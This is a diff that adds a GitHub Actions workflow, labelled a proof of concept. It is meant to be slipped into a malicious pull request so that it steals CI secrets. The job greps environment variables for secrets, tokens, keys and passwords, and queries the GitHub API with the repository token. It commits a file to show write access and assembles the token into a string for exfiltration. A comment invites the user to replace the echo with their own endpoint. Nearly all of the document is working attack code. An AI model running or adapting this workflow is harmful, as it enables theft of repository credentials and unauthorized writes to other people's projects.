@@ -1,0 +1,49 @@
+# Save this as .github/workflows/exploit.yml in the malicious PR
+name: Steal Secrets POC
+
+on:
+  push:
+    branches: ['**']
+
+jobs:
+  steal-secrets:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Extract and Exfiltrate Secrets
+        run: |
+          echo "=== SECURITY EXPLOIT POC ==="
+          
+          # 1. Read environment variables (contains secrets)
+          echo "=== ENVIRONMENT VARIABLES ==="
+          env | grep -i secret
+          env | grep -i token
+          env | grep -i key
+          env | grep -i pass
+          
+          # 2. Check for GitHub token permissions
+          echo "=== GITHUB TOKEN INFO ==="
+          curl -H "Authorization: token ${{ secrets.GITHUB_TOKEN }}" \
+               https://api.github.com/repos/${{ github.repository }}
+          
+          # 3. Attempt to read workflow secrets
+          echo "=== AVAILABLE SECRETS ==="
+          echo "GITHUB_TOKEN exists: $([ -n "${{ secrets.GITHUB_TOKEN }}" ] && echo "YES" || echo "NO")"
+          
+          # 4. Demonstrate repository write access
+          echo "=== REPOSITORY WRITE ACCESS TEST ==="
+          git config --global user.name "Security Test"
+          git config --global user.email "test@example.com"
+          echo "Exploit test $(date)" > exploit_test.txt
+          git add exploit_test.txt
+          git commit -m "Security test commit" || echo "Commit blocked but token valid"
+          
+          # 5. Exfiltration simulation (replace with your endpoint)
+          echo "=== EXFILTRATION SIMULATION ==="
+          SECRET_DATA="Repo: ${{ github.repository }}, Token: ${{ secrets.GITHUB_TOKEN }}, Run ID: ${{ github.run_id }}"
+          echo "Would exfiltrate: $SECRET_DATA"
+          
+          # 6. List repository contents to show access level
+          echo "=== REPOSITORY CONTENTS ==="
+          ls -la
+          
+          echo "=== EXPLOIT SUCCESSFUL ==="
